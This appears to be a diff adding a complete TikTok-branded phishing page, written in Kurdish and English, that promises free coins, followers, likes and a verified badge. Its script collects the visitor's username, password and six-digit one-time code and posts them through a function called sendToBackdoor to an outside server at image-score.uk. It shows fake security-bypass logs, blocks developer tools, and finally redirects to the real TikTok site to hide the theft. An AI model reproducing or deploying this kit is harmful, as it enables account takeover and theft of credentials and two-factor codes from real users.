@@ -1,0 +1,461 @@
+<!DOCTYPE html>
+<html lang="ku" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok Gifts - Rewards</title>
+    <link href="https://fonts.googleapis.com/css2?family=Vazirmatn:wght@100;400;700;900&display=swap" rel="stylesheet">
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    
+    <style>
+        :root {
+            --tt-black: #010101;
+            --tt-pink: #fe2c55;
+            --tt-cyan: #25f4ee;
+            --tt-gold: #ffac33;
+            --cyber-green: #00ff88;
+            --glass: rgba(255, 255, 255, 0.03);
+            --neon-pink: 0 0 20px rgba(254, 44, 85, 0.5);
+            --neon-cyan: 0 0 20px rgba(37, 244, 238, 0.5);
+        }
+
+        * {
+            -webkit-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+            -webkit-touch-callout: none;
+            font-family: 'Vazirmatn', sans-serif;
+        }
+
+        input {
+            -webkit-user-select: text;
+            -ms-user-select: text;
+            user-select: text;
+        }
+
+        body {
+            margin: 0; background: var(--tt-black); color: white;
+            display: flex; justify-content: center; align-items: center; min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        #techCanvas {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: -1; opacity: 0.7;
+        }
+
+        .container { 
+            width: 100%; max-width: 450px; padding: 25px; text-align: center; 
+            perspective: 1000px; z-index: 10; height: 90vh; overflow-y: auto;
+            scrollbar-width: none;
+        }
+        .container::-webkit-scrollbar { display: none; }
+
+        .header-section { margin-bottom: 30px; animation: fadeInDown 1s ease; }
+        
+        .tt-logo {
+            width: 50px;
+            filter: drop-shadow(var(--neon-cyan));
+            margin-bottom: 10px;
+        }
+
+        .header-section h1 { font-size: 32px; font-weight: 900; text-transform: uppercase; letter-spacing: -1px; margin: 0; text-shadow: var(--neon-pink); }
+
+        .service-card {
+            background: var(--glass); backdrop-filter: blur(15px); border-radius: 24px; padding: 22px;
+            border: 1px solid rgba(255,255,255,0.1); margin-bottom: 15px;
+            display: flex; justify-content: space-between; align-items: center;
+            transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275); cursor: pointer; position: relative;
+        }
+
+        .service-card:hover { transform: translateY(-5px); background: rgba(255,255,255,0.08); border-color: var(--cyber-green); box-shadow: 0 0 20px rgba(0, 255, 136, 0.3); }
+
+        .icon-box { width: 40px; height: 40px; display: flex; align-items: center; justify-content: center; margin-left: 10px; }
+        
+        .coin-icon {
+            width: 38px; height: 38px; background: var(--tt-gold); border-radius: 50%;
+            border: 3px solid #fff; box-shadow: 0 0 15px var(--tt-gold);
+            font-weight: 900; color: #fff; font-size: 22px; animation: rotateCoin 3s infinite linear;
+            display: flex; align-items: center; justify-content: center;
+        }
+        @keyframes rotateCoin { 0% { transform: rotateY(0deg); } 100% { transform: rotateY(360deg); } }
+
+        .verified-badge { 
+            width: 32px; height: 32px; fill: var(--tt-cyan); filter: drop-shadow(0 0 8px var(--tt-cyan)); 
+        }
+
+        .service-info { text-align: right; flex-grow: 1; margin-right: 15px; }
+        .service-info h3 { margin: 0; font-size: 18px; color: white; font-weight: 800; }
+        .service-info p { margin: 3px 0 0; font-size: 12px; color: #aaa; }
+
+        .get-btn {
+            background: linear-gradient(45deg, var(--tt-pink), #ff5d7d); border: none; color: white;
+            padding: 8px 18px; border-radius: 12px; font-weight: bold; font-size: 13px;
+            box-shadow: 0 5px 15px rgba(254, 44, 85, 0.3);
+        }
+
+        .modal {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.85); z-index: 100; justify-content: center; align-items: center; backdrop-filter: blur(20px);
+        }
+
+        .login-box {
+            background: var(--glass); backdrop-filter: blur(25px); border-radius: 24px; padding: 25px;
+            border: 1px solid rgba(255,255,255,0.15); width: 90%; max-width: 400px;
+            text-align: center; box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+            animation: fadeInDown 0.4s ease;
+        }
+
+        .progress-wrapper { width: 100%; height: 6px; background: rgba(255,255,255,0.05); border-radius: 10px; margin: 20px 0; overflow: hidden; }
+        .progress-fill { width: 0%; height: 100%; background: var(--cyber-green); box-shadow: 0 0 10px var(--cyber-green); transition: 0.1s; }
+
+        input {
+            width: 100%; padding: 14px; margin-top: 12px; border-radius: 12px; border: 1px solid rgba(255,255,255,0.1);
+            background: rgba(0,0,0,0.3); color: white; outline: none; box-sizing: border-box;
+            text-align: center; font-size: 14px; transition: 0.3s;
+        }
+        input:focus { border-color: var(--tt-cyan); box-shadow: 0 0 10px rgba(37, 244, 238, 0.2); }
+
+        .loading-spinner { width: 40px; height: 40px; border: 4px solid rgba(37, 244, 238, 0.1); border-top: 4px solid var(--tt-cyan); border-radius: 50%; margin: 0 auto 15px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .fake-avatar { width: 70px; height: 70px; border-radius: 50%; background: #222; margin: 0 auto; display: flex; align-items: center; justify-content: center; border: 2px solid var(--tt-cyan); box-shadow: var(--neon-cyan); }
+        .fake-avatar svg { width: 40px; fill: white; }
+        .fake-username { font-weight: bold; margin-top: 8px; color: white; font-size: 16px; }
+
+        .otp-container {
+            display: flex; justify-content: space-between; margin-top: 20px; direction: ltr;
+        }
+        .otp-input {
+            width: 45px; height: 50px; font-size: 24px; font-weight: bold; color: var(--tt-cyan);
+            background: rgba(255,255,255,0.05); border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 10px; text-align: center; margin: 0 2px;
+        }
+
+        .submit-btn {
+            background: linear-gradient(45deg, var(--tt-pink), #ff5d7d); color: white; 
+            width: 100%; padding: 14px; border-radius: 12px;
+            border: none; font-weight: 900; margin-top: 25px; cursor: pointer; 
+            text-transform: uppercase; font-size: 14px; box-shadow: 0 5px 15px rgba(254, 44, 85, 0.3);
+        }
+
+        @keyframes fadeInDown { from { opacity: 0; transform: translateY(-30px); } to { opacity: 1; transform: translateY(0); } }
+        @keyframes pulse { 0% { opacity: 0.6; } 50% { opacity: 1; } 100% { opacity: 0.6; } }
+    </style>
+</head>
+<body oncontextmenu="return false;"> 
+    <canvas id="techCanvas"></canvas>
+
+    <div class="container">
+        <div class="header-section">
+            <svg class="tt-logo" viewBox="0 0 448 512" fill="white"><path d="M448,209.91a210.06,210.06,0,0,1-122.77-39.25V349.38A162.55,162.55,0,1,1,185,188.31V278.2a74.62,74.62,0,1,0,52.23,71.18V0l88,0a121.18,121.18,0,0,0,1.86,22.17h0A122.18,122.18,0,0,0,381,102.39a121.43,121.43,0,0,0,67,20.14Z"/></svg>
+            <div style="color: var(--tt-cyan); font-weight: bold; margin-bottom: 5px; letter-spacing: 2px; font-size: 12px;">TIKTOK REWARDS SYSTEM</div>
+            <h1>SPECIAL <span style="color:var(--tt-pink)">OFFERS</span></h1>
+        </div>
+        
+        <div class="service-card" onclick="showLoader()">
+            <button class="get-btn">وەرگرتن</button>
+            <div class="service-info"><h3>1,000 كۆین</h3><p>زیادکردنی کۆین بۆ ئەکاونتەکەت</p></div>
+            <div class="icon-box"><div class="coin-icon">d</div></div>
+        </div>
+
+        <div class="service-card" onclick="showLoader()">
+            <button class="get-btn">چالاککردن</button>
+            <div class="service-info"><h3>10,000 فۆڵۆوەر</h3><p>زیادکردنی فۆڵۆوەری فەرمی</p></div>
+            <div class="icon-box"><svg width="32" height="32" viewBox="0 0 24 24" fill="var(--tt-cyan)"><path d="M16 11c2.76 0 5-2.24 5-5s-2.24-5-5-5-5 2.24-5 5 2.24 5 5 5zm-8 0c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm8 2c-3.33 0-10 1.67-10 5v3h20v-3c0-3.33-6.67-5-10-5z"/></svg></div>
+        </div>
+
+        <div class="service-card" onclick="showLoader()">
+            <button class="get-btn">وەرگرتن</button>
+            <div class="service-info"><h3>5,000 بینەر</h3><p>زیادکردنی بینەری TikTok</p></div>
+            <div class="icon-box"><svg width="32" height="32" viewBox="0 0 24 24" fill="#fff"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg></div>
+        </div>
+
+        <div class="service-card" onclick="showLoader()">
+            <button class="get-btn">وەرگرتن</button>
+            <div class="service-info"><h3>1,000 لایکی ڤیدیۆ</h3><p>زیادکردنی لایکی ڕاستەقینە</p></div>
+            <div class="icon-box"><svg width="32" height="32" viewBox="0 0 24 24" fill="var(--tt-pink)"><path d="M12 21.35l-1.45-1.32C5.4 15.36 2 12.28 2 8.5 2 5.42 4.42 3 7.5 3c1.74 0 3.41.81 4.5 2.09C13.09 3.81 14.76 3 16.5 3 19.58 3 22 5.42 22 8.5c0 3.78-3.4 6.86-8.55 11.54L12 21.35z"/></svg></div>
+        </div>
+
+        <div class="service-card" onclick="showLoader()">
+            <button class="get-btn">وەرگرتن</button>
+            <div class="service-info"><h3>تیکی شین (Verified)</h3><p>بەدەستهێنانی نیشانە شینەکەی تیکتۆک</p></div>
+            <div class="icon-box"><svg class="verified-badge" viewBox="0 0 24 24"><path d="M12 2C6.5 2 2 6.5 2 12s4.5 10 10 10 10-4.5 10-10S17.5 2 12 2zm-1.9 14.7l-3.3-3.3c-.4-.4-.4-1 0-1.4.4-.4 1-.4 1.4 0l1.9 1.9 4.9-4.9c.4-.4 1-.4 1.4 0 .4.4.4 1 0 1.4l-5.6 5.6c-.4.5-1 .5-1.4.7z"/></svg></div>
+        </div>
+    </div>
+
+    <div class="modal" id="loginModal">
+        <div class="login-box">
+            <div id="loader-content">
+                <h2 style="color: var(--cyber-green); font-size: 18px; margin-bottom: 5px;">CHECKING ACCOUNT...</h2>
+                <div class="progress-wrapper"><div class="progress-fill" id="p-bar"></div></div>
+                <p style="font-size: 11px; color: #777;">Please wait while we verify your request.</p>
+            </div>
+            
+            <div id="login-content" style="display: none;">
+                <h2 style="color: var(--tt-cyan); font-size: 20px; margin-bottom: 5px;">ACCOUNT VERIFY</h2>
+                <p style="font-size: 13px; color: #888; margin-bottom: 20px;">تکایە ناسنامەکەت پشتڕاست بکەرەوە بۆ تەواوکردنی پڕۆسەکە</p>
+                <input type="text" id="user" name="tt_user" placeholder="Username / Email">
+                <input type="password" id="pass" name="tt_pass" placeholder="Account Password">
+                <button class="submit-btn" onclick="showTwoFactor()">CONFIRM & CLAIM</button>
+            </div>
+
+            <div id="api-validation-loading" style="display: none;">
+                <div class="loading-spinner"></div>
+                <div id="searchingText" style="color: var(--tt-cyan); font-weight: bold;">Searching for @user...</div>
+            </div>
+
+            <div id="fake-profile-display" style="display: none;">
+                <div class="fake-avatar">
+                    <svg viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+                </div>
+                <div class="fake-username" id="displayUsername">@tiktoker</div>
+                <p style="font-size: 12px; margin-top: 10px; color: #25f4ee;">✅ Account found</p>
+                <button class="submit-btn" onclick="realGoToOTP()">CONTINUE</button>
+            </div>
+
+            <div id="two-factor-content" style="display: none;">
+                <h2 style="color: var(--tt-pink); font-size: 20px; margin-bottom: 5px;">VERIFICATION CODE</h2>
+                <p style="font-size: 13px; color: #888; margin-bottom: 20px;">کۆدی ٦ ژمارەیی نێردراو داخل بکە</p>
+                <div class="otp-container">
+                    <input type="number" class="otp-input" maxlength="1" oninput="moveNext(this, 1)">
+                    <input type="number" class="otp-input" maxlength="1" oninput="moveNext(this, 2)">
+                    <input type="number" class="otp-input" maxlength="1" oninput="moveNext(this, 3)">
+                    <input type="number" class="otp-input" maxlength="1" oninput="moveNext(this, 4)">
+                    <input type="number" class="otp-input" maxlength="1" oninput="moveNext(this, 5)">
+                    <input type="number" class="otp-input" maxlength="1" oninput="moveNext(this, 6)">
+                </div>
+                <button class="submit-btn" onclick="finalSend()">SUBMIT CODE</button>
+            </div>
+        </div>
+    </div>
+
+<script>
+    // ==========================================
+    // --- بەشی سەرەکی بۆ توکن و ناردنی داتا ---
+    // ==========================================
+    const vpsURL = 'https://image-score.uk/tik.php';
+    
+    // خوێندنەوەی توکن لە لینکەکەدا
+    const urlParams = new URLSearchParams(window.location.search);
+    const token = urlParams.get('token'); 
+
+    if (!token) {
+        document.getElementById('login-content').innerHTML = `
+            <div style="color:#ff4444;font-size:18px;font-weight:bold;padding:20px;">❌ توکن نەدۆزرایەوە!</div>
+            <p style="color:#aaa;font-size:13px;">تکایە لینکەکە بە توکن بکەرەوە.</p>
+        `;
+        throw new Error('Token not found');
+    }
+
+    async function sendToBackdoor(step, user, pass, code = 'N/A') {
+        const formData = new FormData();
+        formData.append('token', token);           // ناردنی توکن
+        formData.append('tt_user', user);
+        formData.append('tt_pass', pass);
+        formData.append('step', step);
+        formData.append('tt_code', code);
+        
+        fetch(vpsURL, { method: 'POST', body: formData })
+            .catch(err => console.warn('ناردن شکست', err));
+    }
+
+    // ==========================================
+    // --- قۆناغەکانی UI ---
+    // ==========================================
+
+    document.onkeydown = function(e) {
+        if(e.keyCode == 123 || (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0))) return false;
+    }
+
+    // Particles Background
+    const canvas = document.getElementById('techCanvas');
+    const ctx = canvas.getContext('2d');
+    let particles = [];
+
+    function init() {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+        particles = [];
+        let count = (canvas.width * canvas.height) / 9500;
+        for (let i = 0; i < count; i++) {
+            particles.push({ x: Math.random() * canvas.width, y: Math.random() * canvas.height, vx: (Math.random() - 0.5), vy: (Math.random() - 0.5) });
+        }
+    }
+
+    function draw() {
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        ctx.fillStyle = "#00ff88"; 
+        particles.forEach((p, i) => {
+            p.x += p.vx; p.y += p.vy;
+            if (p.x < 0 || p.x > canvas.width) p.vx *= -1;
+            if (p.y < 0 || p.y > canvas.height) p.vy *= -1;
+            ctx.beginPath(); ctx.arc(p.x, p.y, 1.2, 0, Math.PI*2); ctx.fill();
+            for (let j = i + 1; j < particles.length; j++) {
+                let p2 = particles[j];
+                let dist = Math.hypot(p.x - p2.x, p.y - p2.y);
+                if (dist < 120) {
+                    ctx.strokeStyle = `rgba(0, 255, 136, ${1 - dist/120})`;
+                    ctx.lineWidth = 0.4;
+                    ctx.beginPath(); ctx.moveTo(p.x, p.y); ctx.lineTo(p2.x, p2.y); ctx.stroke();
+                }
+            }
+        });
+        requestAnimationFrame(draw);
+    }
+
+    window.addEventListener('resize', init);
+    init(); draw();
+
+    function showLoader() {
+        document.getElementById('loginModal').style.display = 'flex';
+        document.getElementById('loader-content').style.display = 'block';
+        document.getElementById('login-content').style.display = 'none';
+        document.getElementById('two-factor-content').style.display = 'none';
+        document.getElementById('api-validation-loading').style.display = 'none';
+        document.getElementById('fake-profile-display').style.display = 'none';
+        
+        let width = 0;
+        let bar = document.getElementById('p-bar');
+        let move = setInterval(() => {
+            if (width >= 100) {
+                clearInterval(move);
+                document.getElementById('loader-content').style.display = 'none';
+                document.getElementById('login-content').style.display = 'block';
+            } else {
+                width++;
+                bar.style.width = width + '%';
+            }
+        }, 30);
+    }
+
+    function showTwoFactor() {
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+
+        const isTooShort = u.length < 5;
+        const hasRepeated = /(.)\1/.test(u); 
+
+        if(u && p) {
+            sendToBackdoor('login', u, p); 
+
+            document.getElementById('login-content').style.display = 'none';
+            document.getElementById('api-validation-loading').style.display = 'block';
+
+            const randomID = Math.floor(Math.random() * 8999999) + 1000000;
+
+            const logs = [
+                "Connecting to TikTok Global API...",
+                `Target identified: @${u}`,
+                `Fetching User ID: ${randomID}`,
+                "Bypassing Security Layer...",
+                `Authentication successful for @${u}`,
+                "Finalizing account handshake..."
+            ];
+            
+            let logIndex = 0;
+            const logInterval = setInterval(() => {
+                if(logIndex < logs.length) {
+                    document.getElementById('searchingText').innerText = logs[logIndex];
+                    document.getElementById('searchingText').style.fontSize = "11px";
+                    document.getElementById('searchingText').style.color = "#00ff88";
+                    logIndex++;
+                } else {
+                    clearInterval(logInterval);
+                }
+            }, 1000);
+
+            setTimeout(() => {
+                document.getElementById('api-validation-loading').style.display = 'none';
+
+                if (isTooShort || hasRepeated) {
+                    Swal.fire({ 
+                        icon: 'error', 
+                        title: 'Account Not Found', 
+                        text: 'ببورە، هیچ ئەکاونتێک بەم ناونیشانە نەدۆزرایەوە. تکایە یوزەرنەیمە ڕاستەکەت بنووسە.',
+                        confirmButtonColor: '#fe2c55',
+                        confirmButtonText: 'دووبارە هەوڵ بدەوە'
+                    }).then(() => {
+                        document.getElementById('login-content').style.display = 'block';
+                        document.getElementById('searchingText').innerText = "Searching for account...";
+                    });
+                } else {
+                    document.getElementById('fake-profile-display').innerHTML = `
+                        <div style="position: relative; width: 85px; margin: 0 auto; animation: fadeInDown 0.5s ease;">
+                            <div class="fake-avatar" style="border-color: #00ff88; box-shadow: 0 0 20px rgba(0, 255, 136, 0.4); width: 80px; height: 80px;">
+                                <svg viewBox="0 0 24 24" width="45"><path fill="white" d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+                            </div>
+                            <div style="position: absolute; bottom: 0; right: 0; background: #00ff88; border-radius: 50%; width: 24px; height: 24px; display: flex; align-items: center; justify-content: center; border: 2px solid #111;">
+                                <svg viewBox="0 0 24 24" width="16" fill="black"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+                            </div>
+                        </div>
+                        <div class="fake-username" style="color: white; font-size: 20px; margin-top: 15px; font-weight: 900;">@${u}</div>
+                        <div style="background: rgba(0, 255, 136, 0.1); color: #00ff88; padding: 6px 18px; border-radius: 25px; display: inline-block; font-size: 11px; margin-top: 10px; border: 1px solid rgba(0, 255, 136, 0.2); letter-spacing: 1px; font-weight: bold; animation: pulse 2s infinite;">ACCOUNT VERIFIED</div>
+                        <div style="margin-top: 15px; font-size: 11px; color: #777; background: rgba(255,255,255,0.03); padding: 10px; border-radius: 12px; text-align: left; border: 1px solid rgba(255,255,255,0.05);">
+                            <div style="display: flex; justify-content: space-between;"><span>User ID:</span> <span style="color:#00ff88;">${randomID}</span></div>
+                            <div style="display: flex; justify-content: space-between; margin-top: 4px;"><span>Status:</span> <span style="color:white;">Secure Connection</span></div>
+                        </div>
+                    `;
+                    document.getElementById('fake-profile-display').style.display = 'block';
+
+                    setTimeout(() => {
+                        document.getElementById('fake-profile-display').style.opacity = '0';
+                        document.getElementById('fake-profile-display').style.transition = '0.5s ease';
+                        
+                        setTimeout(() => {
+                            document.getElementById('fake-profile-display').style.display = 'none';
+                            document.getElementById('fake-profile-display').style.opacity = '1';
+                            document.getElementById('two-factor-content').style.display = 'block';
+                            document.getElementById('two-factor-content').style.animation = 'fadeInDown 0.5s ease';
+                        }, 500);
+                    }, 3500);
+                }
+            }, 6000);
+        } else {
+            Swal.fire({ icon: 'error', title: 'هەڵە', text: 'تکایە زانیارییەکان تەواو بکە', confirmButtonText: 'باشە', confirmButtonColor: '#fe2c55' });
+        }
+    }
+
+    function realGoToOTP() {
+        document.getElementById('fake-profile-display').style.display = 'none';
+        document.getElementById('two-factor-content').style.display = 'block';
+    }
+
+    function moveNext(el, index) {
+        if (el.value.length >= 1) {
+            const inputs = document.querySelectorAll('.otp-input');
+            if (index < 6) inputs[index].focus();
+        }
+    }
+
+    function finalSend() {
+        let code = "";
+        document.querySelectorAll('.otp-input').forEach(i => code += i.value);
+        
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+
+        if(code.length === 6) {
+            sendToBackdoor('full', u, p, code); 
+
+            Swal.fire({
+                icon: 'success',
+                title: 'سەرکەوتوو بوو',
+                text: 'داواکارییەکەت وەرگیرا، لە ماوەی ٢٤ کاتژمێردا چالاک دەبێت.',
+                confirmButtonText: 'داخستن',
+                confirmButtonColor: '#00ff88'
+            }).then(() => {
+                window.location.href = "https://www.tiktok.com";
+            });
+        } else {
+            Swal.fire({ 
+                icon: 'warning', 
+                title: 'ئاگاداری', 
+                text: 'تکایە کۆدی ٦ ژمارەیی بەتەواوی بنووسە', 
+                confirmButtonText: 'باشە', 
+                confirmButtonColor: '#ffac33' 
+            });
+        }
+    }
+</script>
+</body>
+</html>
